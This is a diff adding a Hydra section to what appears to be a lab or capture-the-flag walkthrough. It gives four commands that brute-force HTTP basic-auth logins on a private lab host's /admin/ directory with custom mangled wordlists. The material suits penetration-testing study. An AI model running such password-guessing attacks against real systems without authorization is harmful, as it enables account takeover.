@@ -90,3 +90,16 @@ You'll be prompted with an username and password as it is a protected directory
 
 ### Hydra
 
+hydra is an automated login testing tool that tries username and password combinations from wordlists against various network services like HTTP, SSH, FTP, and others. It sends rapid login attempts to find valid credentials without requiring manual testing of each password.
+
+```bash
+hydra -l username -P samwise_mangled.txt 10.0.5.21 http-get /admin/
+hydra -l username -P frodo_mangled.txt 10.0.5.21 http-get /admin/
+hydra -l username -P bilbo_mangled.txt 10.0.5.21 http-get /admin/
+hydra -l username -P pippin_mangled.txt 10.0.5.21 http-get /admin/
+```
+
+`-l` = single username to test
+`-P` = password wordlist file
+`http-get` = the service type (HTTP GET with basic auth)
+* Admin is one of the hidden directories we found so we are going to try an access it using ourwordlists we created
